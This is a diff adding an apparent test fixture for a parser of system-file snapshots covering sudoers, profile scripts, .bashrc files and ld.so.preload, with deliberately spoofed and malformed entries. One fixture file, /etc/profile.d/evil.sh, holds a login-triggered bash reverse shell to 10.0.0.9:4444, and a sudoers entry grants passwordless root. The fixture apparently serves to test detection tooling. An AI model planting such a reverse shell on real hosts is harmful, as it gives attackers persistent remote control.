@@ -1,0 +1,25 @@
+DKMARK DK3b1f0c2e-9a4d-4c55-8e21-7f00aa11bb22
+DK3b1f0c2e-9a4d-4c55-8e21-7f00aa11bb22 FILE /etc/sudoers
+#DK df4fcb56bc9f6234f80d87df905bc6c1288a6de5667e2096a6f534a4be9be216 1831 root:440
+Defaults	env_reset
+Defaults	secure_path="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin:/snap/bin"
+root	ALL=(ALL:ALL) ALL
+%sudo	ALL=(ALL:ALL) ALL
+@includedir /etc/sudoers.d
+DK3b1f0c2e-9a4d-4c55-8e21-7f00aa11bb22 FILE /etc/sudoers.d/90-cloud-init-users
+#DK 6005fba7a36a86adde510648946262fc30d5c084003745a7119f78daf5af8ff0 125 root:440
+nick ALL=(ALL) NOPASSWD:ALL
+DK3b1f0c2e-9a4d-4c55-8e21-7f00aa11bb22 FILE /etc/profile.d/bash_completion.sh
+#DK 66f4510566d71c4a49717f54a29d8c4268fd332a49595dbe78c072e06e5ca60f 726 root:644
+if [ -n "${BASH_VERSION-}" -a -n "${PS1-}" -a -z "${BASH_COMPLETION_VERSINFO-}" ]; then
+fi
+DK3b1f0c2e-9a4d-4c55-8e21-7f00aa11bb22 FILE /etc/profile.d/evil.sh
+#DK b57be5671bc8bd0a0676296745b9181adf0504886be7ab283a38f319982cf977 80 root:644
+DKdeadbeef FILE fake header in content should not count
+(bash -i >& /dev/tcp/10.0.0.9/4444 0>&1 &) 2>/dev/null
+DK3b1f0c2e-9a4d-4c55-8e21-7f00aa11bb22 FILE /root/.bashrc
+not a dk line
+DK3b1f0c2e-9a4d-4c55-8e21-7f00aa11bb22 FILE /home/nick/.bashrc
+#DK zz 10 nick:644
+DK3b1f0c2e-9a4d-4c55-8e21-7f00aa11bb22 FILE /etc/ld.so.preload
+#DK e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855 0 root:644
